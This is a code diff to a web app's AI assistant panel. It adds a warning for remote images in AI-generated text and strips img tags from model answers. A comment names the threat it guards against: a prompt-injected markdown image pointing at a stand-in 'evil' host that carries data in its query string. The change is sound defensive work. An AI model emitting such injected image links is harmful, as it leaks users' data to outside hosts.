@@ -294,7 +294,7 @@ const AFA = (() => {
     } else if (WS.img) {
       h += `<div class="afa-res"><img class="afa-img" src="${esc(WS.img.url)}" alt="${esc(WS.img.prompt)}"><div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${esc(IT("discard", "Discard"))}</button><button type="button" class="btn" data-act="afa-retry">${esc(IT("retry", "Try again"))}</button><button type="button" class="btn primary" data-act="afa-img-insert">${esc(IT("insertImg", "Attach and insert"))}</button></div></div>`;
     } else if (WS.result || WS.action) {
-      if (!WS.busy) h += `<div class="afa-res"><div class="lbl">${esc(actLabel(WS.action))}</div><textarea class="ctl afa-out" id="afaResult" aria-label="${esc(IT("resultL", "AI result (you can edit it)"))}">${esc(WS.result)}</textarea>
+      if (!WS.busy) h += `<div class="afa-res"><div class="lbl">${esc(actLabel(WS.action))}</div><textarea class="ctl afa-out" id="afaResult" aria-label="${esc(IT("resultL", "AI result (you can edit it)"))}">${esc(WS.result)}</textarea>${(() => { const hs = W.TrellisSafe ? TrellisSafe.remoteImages(WS.result) : []; return hs.length ? `<p class="px-msg err rtc-warn" role="status" data-rtc-remote-img>${esc(TrellisSafe.t("aiRemoteImg", "This text shows images from other sites ({hosts}). They load, and those sites see it, whenever the text is displayed. Remove them unless you expect them.", { hosts: hs.slice(0, 4).join(", ") }))}</p>` : ""; })() /* rtc (SUP-02) */}
         <div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${esc(IT("discard", "Discard"))}</button><button type="button" class="btn" data-act="afa-retry">${esc(IT("retry", "Try again"))}</button>${tgt.apply ? `<button type="button" class="btn" data-act="afa-insert">${esc(IT("insert", "Insert below"))}</button>${WS.action !== "continue" && hasText ? `<button type="button" class="btn primary" data-act="afa-replace">${esc(tgt.sel ? IT("replaceSel", "Replace selection") : IT("replaceAll", "Replace note"))}</button>` : ""}` : `<button type="button" class="btn primary" data-act="afa-copy">${esc(IT("copy", "Copy"))}</button>`}</div></div>`;
     }
     return h + (WS.result || WS.items || WS.img ? "" : `<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${esc(IT("close", "Close"))}</button></div>`);
@@ -586,7 +586,8 @@ const AFA = (() => {
       const [k, id] = ids[+i];
       if (k === "p") { const p = W.AFP && W.AFP.get && W.AFP.get(id); const tt = p ? String(p.title || "Untitled") : ""; return p ? `<button type="button" class="chip btnchip afa-cite" data-act="nav" data-route="page-${esc(p.id)}" title="${esc(tt)}">${esc(tt.slice(0, 40))}</button>` : ""; }
       const t = S.tasks[id]; return t ? `<button type="button" class="chip btnchip afa-cite" data-act="open" data-id="${esc(t.id)}" title="${esc(t.title)}">${esc(t.title.slice(0, 40))}</button>` : ""; });
-    return h;
+    // rtc (SUP-02): a model answer never loads a remote image by itself (prompt-injected ![](https://evil/?d=…) exfiltration)
+    return W.TrellisSafe ? W.TrellisSafe.aiHTML(h) : h.replace(/<img\b[^>]*>/gi, "");
   }
   async function chatSend(q) {
     if (CH.busy || !q.trim()) return;
